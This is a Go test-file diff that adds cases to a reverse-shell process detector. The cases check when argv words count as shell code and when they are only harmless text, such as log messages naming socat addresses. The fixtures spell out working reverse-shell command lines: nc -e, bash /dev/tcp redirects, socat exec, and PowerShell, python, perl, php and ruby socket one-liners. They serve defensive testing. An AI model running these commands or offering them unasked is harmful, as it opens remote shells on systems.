@@ -381,6 +381,72 @@ func TestDetectReverseShells(t *testing.T) {
 			},
 			wantCount: 1,
 		},
+
+		// A shell's argv read with its word boundaries: only the word after -c
+		// is code; the words after it are the payload's positional arguments
+		// ($0, $1, ...), text like any other program's arguments.
+		{name: "reverse-shell text in a shell's positional arg", processes: []Process{argvProcess("sh", "sh", "-c", "echo", "x; nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "interactive shell text in a positional arg", processes: []Process{argvProcess("bash", "bash", "-c", "echo", "bash -i")}, wantCount: 0},
+		{name: "socat text in a positional arg", processes: []Process{argvProcess("sh", "sh", "-c", "echo", "socat tcp:1.2.3.4:4444 exec:sh")}, wantCount: 0},
+		{name: "empty code word with a reverse shell in the next arg", processes: []Process{argvProcess("sh", "sh", "-c", "", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "busybox shell with reverse-shell text in a positional arg", processes: []Process{argvProcess("busybox", "busybox", "sh", "-c", "echo", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "nohup'd shell with reverse-shell text in a positional arg", processes: []Process{argvProcess("nohup", "nohup", "sh", "-c", "echo", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "reverse-shell text quoted inside the code word", processes: []Process{argvProcess("sh", "sh", "-c", "echo 'nc -e /bin/sh h 4444'")}, wantCount: 0},
+		// `sh -c sh -c 'nc ...'` runs the command `sh` with $0=-c: the words
+		// after the code are not a nested shell's options.
+		{name: "positional args are not a nested shell's options", processes: []Process{argvProcess("sh", "sh", "-c", "sh", "-c", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		// The same patterns stay detected when the code is in the -c word.
+		{name: "reverse shell in the -c word", processes: []Process{argvProcess("sh", "sh", "-c", "x; nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "reverse shell in a -lc word", processes: []Process{argvProcess("sh", "sh", "-lc", "x; nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "reverse shell after -o with a value", processes: []Process{argvProcess("bash", "bash", "-o", "pipefail", "-c", "nc -e /bin/sh evilhost 4444")}, wantCount: 1},
+		{name: "reverse shell after an echo in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "echo 'hi'; nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "bash tcp redirect in the code word", processes: []Process{argvProcess("bash", "bash", "-c", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")}, wantCount: 1},
+		{name: "socat in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "socat tcp:10.0.0.1:4444 exec:sh")}, wantCount: 1},
+		{name: "python one-liner in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "python3 -c 'import socket;s=socket.socket()'")}, wantCount: 1},
+		{name: "perl -MIO in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "perl -MIO::Socket -e 1")}, wantCount: 1},
+		{name: "php -r in the code word", processes: []Process{argvProcess("sh", "sh", "-c", `php -r '$s=fsockopen("10.0.0.1",4444);'`)}, wantCount: 1},
+		{name: "ruby -rsocket in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "ruby -rsocket -e 1")}, wantCount: 1},
+		{name: "pwsh -c with a TCP client", processes: []Process{argvProcess("pwsh", "pwsh", "-c", "$c=New-Object System.Net.Sockets.TCPClient('10.0.0.1',4444)")}, wantCount: 1},
+		{name: "busybox shell with a reverse shell in the -c word", processes: []Process{argvProcess("busybox", "busybox", "sh", "-c", "nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "env-wrapped shell with a reverse shell in the -c word", processes: []Process{argvProcess("env", "env", "A=1", "sh", "-c", "nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "nested shell -c word", processes: []Process{argvProcess("sh", "sh", "-c", "sh -c 'nc -e /bin/sh h 4444'")}, wantCount: 1},
+		{name: "nc -e as argv", processes: []Process{argvProcess("nc", "nc", "-e", "/bin/sh", "h", "4444")}, wantCount: 1},
+		{name: "python -c as argv", processes: []Process{argvProcess("python3", "python3", "-c", "import socket;s=socket.socket()")}, wantCount: 1},
+		{name: "one-word argv keeps the space-split reading", processes: []Process{argvProcess("sh", "sh -c x; nc -e /bin/sh h 4444")}, wantCount: 1},
+		// A spoofed process title (exec -a 'nc -e ...' sleep 30) is matched on
+		// purpose: argv[0] is read as words split by spaces.
+		{name: "spoofed title reading as nc -e", processes: []Process{argvProcess("sleep", "nc -e /bin/bash 192.168.1.1 4444", "30")}, wantCount: 1},
+		{name: "spoofed title reading as a bash redirect", processes: []Process{argvProcess("sleep", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "30")}, wantCount: 1},
+		// /dev/tcp is a shell builtin: a redirect anywhere on the command line
+		// counts, also in a positional argument (see reverseShellAnywhere).
+		{name: "/dev/tcp in a positional arg stays flagged", processes: []Process{argvProcess("bash", "bash", "-c", `eval "$1"`, "_", "exec 3<>/dev/tcp/10.0.0.1/4444")}, wantCount: 1},
+		// A renamed socat is read from argv words, and an argv word can carry
+		// spaces: only a word that is a socat address on its own is one, so
+		// text that mentions an address does not make a reverse shell.
+		{name: "log text naming a socat address", processes: []Process{argvProcess("logger", "logger", "system: worker started", "listening on tcp:localhost:8080")}, wantCount: 0},
+		// Prose after a comma is not a socat option: socat refuses whitespace in
+		// an option name, only a value after = may carry spaces.
+		{name: "log text starting with a socat address and prose after a comma", processes: []Process{argvProcess("logger", "logger", "system: db down", "tcp:db.internal:5432, retrying in 5s")}, wantCount: 0},
+		{name: "log text naming a socat address and a spaced option name", processes: []Process{argvProcess("logger", "logger", "system: db down", "tcp:db.internal:5432,retrying in 5s")}, wantCount: 0},
+		{name: "printf text naming a socat address", processes: []Process{argvProcess("printf", "/usr/bin/printf", "system: %s\n", "db at tcp:db.internal:5432")}, wantCount: 0},
+		{name: "notification text starting with a socat address", processes: []Process{argvProcess("notify-send", "notify-send", "System: deploy done", "tcp:api.example.com:443 is up")}, wantCount: 0},
+		{name: "multi-line argument starting with a socat address", processes: []Process{argvProcess("notify-send", "notify-send", "System: deploy done", "tcp:api.example.com:443\nup")}, wantCount: 0},
+		{name: "json argument naming a socat address", processes: []Process{argvProcess("logger", "logger", "system: worker started", `{"endpoint":"tcp:1.2.3.4:4444"}`)}, wantCount: 0},
+		{name: "node args reading as socat addresses", processes: []Process{argvProcess("node", "node", "exec: run", "tcp:a.example:80 x")}, wantCount: 0},
+		{name: "rg search text naming a socat address", processes: []Process{argvProcess("rg", "rg", "-n", "EXEC:", "docs/socat tcp:10.0.0.1:4444 notes.md")}, wantCount: 0},
+		// A renamed socat keeps matching: the address word and the EXEC: one.
+		{name: "renamed socat as argv", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", "exec:sh -i")}, wantCount: 1},
+		{name: "renamed socat with the EXEC: address first", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
+		{name: "renamed socat with address options", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,reuseaddr", "exec:sh")}, wantCount: 1},
+		// A socat option value may carry spaces; only the address part, up to the
+		// first comma, must be one word (socat refuses whitespace in it).
+		{name: "renamed socat with an option value carrying a space", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y")}, wantCount: 1},
+		// socat reads a comma nested at \x, in quotes or in a bracket group as
+		// part of the option value, so the address is still one argv word.
+		{name: "renamed socat with an escaped comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", `tcp:10.0.0.1:4444,setsockopt-string=1:7:x\, y`)}, wantCount: 1},
+		{name: "renamed socat with a quoted comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", `tcp:10.0.0.1:4444,setsockopt-string=1:7:"x, y"`)}, wantCount: 1},
+		{name: "renamed socat with a bracketed comma in an option value", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444,setsockopt-string=1:7:(x, y)")}, wantCount: 1},
+		{name: "renamed socat with a spaced option value and the address first", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,setsockopt-string=1:7:x y", "exec:sh")}, wantCount: 1},
 	}
 
 	for _, tt := range tests {
@@ -391,6 +457,12 @@ func TestDetectReverseShells(t *testing.T) {
 			}
 		})
 	}
+}
+
+// argvProcess builds a process the way the collector records one: Argv with
+// its word boundaries and Command as the space-joined form.
+func argvProcess(name string, argv ...string) Process {
+	return Process{PID: 1, User: "1000", Name: name, Argv: argv, Command: strings.Join(argv, " ")}
 }
 
 // snapshotWith builds a minimal MonitorSnapshot carrying a single process with
